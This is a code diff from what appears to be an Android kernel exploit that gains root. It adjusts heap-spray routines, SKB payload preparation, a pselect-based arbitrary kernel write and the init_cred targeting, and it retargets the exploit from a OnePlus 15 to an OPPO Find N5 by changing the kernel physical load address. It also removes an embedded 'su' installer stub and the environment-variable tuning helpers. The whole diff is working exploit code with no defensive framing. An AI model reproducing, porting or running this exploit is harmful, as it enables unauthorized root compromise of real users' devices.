@@ -67,15 +67,6 @@ uintptr_t cleanup_kernelsnitch(void) {
 }
 
 __attribute__((weak))
-int install_embedded_su(pid_t *daemon_pid) {
-  if (daemon_pid) {
-    *daemon_pid = -1;
-  }
-  errno = ENOSYS;
-  return 0;
-}
-
-__attribute__((weak))
 int install_embedded_wallpaper(void) {
   errno = ENOSYS;
   return 0;
@@ -268,9 +259,9 @@ int has_zero_byte(uintptr_t value) {
 
 /* Physical load address of the kernel image. Chosen by the bootloader, so it
  * varies per SoC/board and is NOT derivable from the kernel image or DT.
- * Verified on OnePlus 15 (SM8850/canoe) via /proc/iomem "Kernel code" =
+ * Verified on OPPO Find N5 (PHK110) via /proc/iomem "Kernel code" =
  * 0xc7810000 (= _stext; _text is 0x10000 lower) -> 0xc7800000, stable across
- * boots. Override at runtime with KPHYS=0x... when porting to a new board. */
+ * boots on PHK110. */
 uint64_t p0_kernel_phys_load = P0_KERNEL_PHYS_LOAD;
 
 /* Per-device image address of init_cred, set from the offsets table by main.c.
@@ -278,10 +269,6 @@ uint64_t p0_kernel_phys_load = P0_KERNEL_PHYS_LOAD;
 uintptr_t g_init_cred_image = INIT_CRED;
 
 void init_p0_profile(void) {
-  char *v = getenv("KPHYS");
-  if (v) {
-    p0_kernel_phys_load = strtoull(v, NULL, 0);
-  }
   pr_info("p0 kernel_phys_load=%016llx delta=%016llx\n",
           (unsigned long long)p0_kernel_phys_load,
           (unsigned long long)(p0_kernel_phys_load - P0_PHYS_OFFSET));
@@ -480,8 +467,8 @@ int clone_memfd(void) {
   return fd;
 }
 
-void prepare_ctxs(void) {
-  int prepare_slabs = env_int_range("PREPARE_SLABS", 32, 4, 64);
+void prepare_ctxs(int payload_mode) {
+  int prepare_slabs = payload_mode == PAGE_PAYLOAD_SLIDE ? 8 : 12;
   prepare_ctx.mm_cnt = prepare_slabs * mm_objs_per_slab;
   prepare_ctx.childs = calloc(sizeof(pid_t), prepare_ctx.mm_cnt);
   prepare_ctx.memfds = calloc(sizeof(int), prepare_ctx.mm_cnt);
@@ -638,7 +625,7 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
 uintptr_t prepare_kernel_page(int payload_mode) {
   close_reclaim_sockets();
   mm_objs_per_slab = ORDER3_SIZE / MM_STRUCT_SZ;
-  prepare_ctxs();
+  prepare_ctxs(payload_mode);
 
   skb_buf = malloc(SKB_SEND_SIZE);
   memset(skb_buf, 0x41, SKB_SEND_SIZE);
@@ -792,7 +779,7 @@ uintptr_t prepare_good_kernel_page(int payload_mode) {
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
     max_attempts = SLIDE_KERNEL_PAGE_SETUP_ATTEMPTS;
   } else if (payload_mode == PAGE_PAYLOAD_FOPS) {
-    max_attempts = env_int_range("FOPS_MAX_ATTEMPTS", 24, 4, 72);
+    max_attempts = 4;
   }
   struct timespec deadline;
   clock_gettime(CLOCK_MONOTONIC, &deadline);
@@ -895,26 +882,4 @@ void set_pselect_write(uintptr_t target, uintptr_t value) {
   pselect_custom_target = target;
   pselect_custom_value = value;
   pselect_custom_write = 1;
-}
-
-/* Environment variable helpers used by fops.c */
-int env_flag(const char *name, int def) {
-  char *v = getenv(name);
-  if (!v) return def;
-  return atoi(v);
-}
-
-int env_int_range(const char *name, int def, int min, int max) {
-  char *v = getenv(name);
-  if (!v) return def;
-  int val = (int)strtol(v, NULL, 0);
-  if (val < min) return min;
-  if (val > max) return max;
-  return val;
-}
-
-unsigned long env_ulong(const char *name, unsigned long def) {
-  char *v = getenv(name);
-  if (!v) return def;
-  return strtoul(v, NULL, 0);
 }
